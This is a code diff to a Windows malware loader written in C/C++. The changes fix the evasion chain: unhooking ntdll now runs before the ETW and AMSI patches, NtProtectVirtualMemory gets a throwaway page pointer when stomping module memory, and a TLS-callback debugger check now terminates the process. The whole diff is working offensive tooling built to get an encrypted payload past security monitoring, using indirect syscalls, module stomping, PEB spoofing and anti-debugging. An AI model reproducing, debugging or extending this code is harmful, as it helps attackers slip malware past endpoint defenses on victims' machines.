@@ -20,6 +20,7 @@
 extern "C" {
     BOOL InitNtApi(void);
     void PolyIslands_Touch(void);
+    extern volatile DWORD g_TlsDebugDetected;
 }
 
 typedef LPVOID   (WINAPI *pfnVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
@@ -209,11 +210,13 @@ static void Loader_OpsecPhase(LOADER_CTX* ctx) {
     if (!Loader_PatchEtw(ctx)) return;
     Loader_PatchAmsi(ctx);
 #elif POLY_VARIANT == 3
-    /* Spoof → ETW → AMSI → Unhook → XTEA → PEB */
+    /* Spoof → Unhook → ETW → AMSI → XTEA → PEB
+     * Unhook must precede ETW: it rewrites every differing ntdll .text page
+     * from the clean KnownDlls copy, which would restore EtwEventWrite. */
     if (!Loader_InitSpoof(ctx)) return;
+    Loader_Unhook(ctx);
     if (!Loader_PatchEtw(ctx)) return;
     Loader_PatchAmsi(ctx);
-    Loader_Unhook(ctx);
     Loader_DecryptXtea(ctx);
     Loader_SpoofPeb(ctx);
 #else
@@ -234,11 +237,11 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
 
     PVOID execBuf;
     if (ctx->opsecFlags & OPSEC_FLAG_MODULE_OVERLOAD) {
-        execBuf = ModuleOverload_Alloc(ctx->payloadSize, ctx->dll_indices,
+        execBuf = ModuleOverload_Alloc(ctx->mutatedStubSize, ctx->dll_indices,
                                        &pOriginalDllBytes, &originalDllBytesSize,
                                        &pOverloadViewBase);
     } else {
-        execBuf = ModuleStomp_Alloc(ctx->payloadSize, ctx->dll_indices,
+        execBuf = ModuleStomp_Alloc(ctx->mutatedStubSize, ctx->dll_indices,
                                     &pOriginalDllBytes, &originalDllBytesSize);
     }
 
@@ -254,7 +257,7 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
 
     if (!Syscalls_GetParamsByHash(g_Hash_ZwProtectVirtualMemory,
                                   &ctx->dwProtectSsn, &ctx->pProtectTrampoline)) {
-        custom_memset(execBuf, 0, ctx->payloadSize);
+        custom_memset(execBuf, 0, ctx->mutatedStubSize);
         custom_memset(ctx->pEncryptedPayload, 0, ctx->payloadSize);
         ctx->pVirtualFree(ctx->pEncryptedPayload, 0, MEM_RELEASE);
         Loader_Die(ctx, 34);
@@ -264,13 +267,20 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
     SetSyscallParams(ctx->dwProtectSsn, ctx->pProtectTrampoline);
     pfnNtProtect_t pNtProtect = (pfnNtProtect_t)HellsHallSyscall;
 
+    /* TRAP: execBuf now points at a function inside the host's .pdata, so it is
+     * function-aligned but NOT page-aligned.  NtProtectVirtualMemory rounds the
+     * base address down to a page boundary and writes the rounded value back
+     * through the pointer — passing &execBuf would silently retarget the
+     * decryptor call below to the page base (garbage → crash).  Every protect
+     * uses this throwaway copy; execBuf itself is only ever read. */
+    PVOID  pPage        = execBuf;
     ULONG  dwOldProtect = 0;
     SIZE_T regionSize   = (SIZE_T)ctx->mutatedStubSize;
 
     SetSyscallParams(ctx->dwProtectSsn, ctx->pProtectTrampoline);
-    NTSTATUS status = pNtProtect((HANDLE)-1, &execBuf, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    NTSTATUS status = pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
     if (!NT_SUCCESS(status)) {
-        custom_memset(execBuf, 0, ctx->payloadSize);
+        custom_memset(execBuf, 0, ctx->mutatedStubSize);
         custom_memset(ctx->pEncryptedPayload, 0, ctx->payloadSize);
         ctx->pVirtualFree(ctx->pEncryptedPayload, 0, MEM_RELEASE);
         Loader_Die(ctx, 34);
@@ -281,15 +291,16 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
     typedef void (*DecryptFn_t)(PBYTE pPayload);
     ((DecryptFn_t)execBuf)(pCompressedPayload);
 
-    regionSize = ctx->payloadSize;
+    pPage      = execBuf;
+    regionSize = (SIZE_T)ctx->mutatedStubSize;
     SetSyscallParams(ctx->dwProtectSsn, ctx->pProtectTrampoline);
-    pNtProtect((HANDLE)-1, &execBuf, &regionSize, PAGE_READWRITE, &dwOldProtect);
+    pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_READWRITE, &dwOldProtect);
 
     DWORD compressedSize = ctx->payloadSize - ctx->mutatedStubSize;
     ctx->pDecompressedPE = NULL;
     if (!DecompressPayload(pCompressedPayload, compressedSize,
                            &ctx->pDecompressedPE, ctx->origDecompSize)) {
-        custom_memset(execBuf, 0, ctx->payloadSize);
+        custom_memset(execBuf, 0, ctx->mutatedStubSize);
         custom_memset(ctx->pEncryptedPayload, 0, ctx->payloadSize);
         ctx->pVirtualFree(ctx->pEncryptedPayload, 0, MEM_RELEASE);
         Loader_Die(ctx, 34);
@@ -300,13 +311,13 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
     ctx->pVirtualFree(ctx->pEncryptedPayload, 0, MEM_RELEASE);
     ctx->pEncryptedPayload = NULL;
 
-    custom_memset(execBuf, 0, ctx->payloadSize);
+    custom_memset(execBuf, 0, ctx->mutatedStubSize);
 
     if (pOriginalDllBytes && originalDllBytesSize) {
         custom_memcpy(execBuf, pOriginalDllBytes, originalDllBytesSize);
 
         SIZE_T restoreSize  = originalDllBytesSize;
-        PVOID  pRestoreBase = execBuf;
+        PVOID  pRestoreBase = execBuf;      /* rounded down + written back by the kernel */
         SetSyscallParams(ctx->dwProtectSsn, ctx->pProtectTrampoline);
         pNtProtect((HANDLE)-1, &pRestoreBase, &restoreSize, PAGE_EXECUTE_READ, &dwOldProtect);
 
@@ -388,6 +399,11 @@ extern "C" int EntryPoint() {
     DWORD dwExtractionError = 0;
     if (!Loader_LoadPayload(&ctx, &dwExtractionError))
         Loader_Die(&ctx, dwExtractionError);
+
+    /* The TLS callback runs before EntryPoint and can only record its verdict —
+     * --disable tls is a metadata flag now, so the decision belongs here. */
+    if (!(ctx.opsecFlags & OPSEC_FLAG_NO_TLS) && g_TlsDebugDetected)
+        Loader_Die(&ctx, 45);
 
     Loader_BlockDlls(&ctx);
 
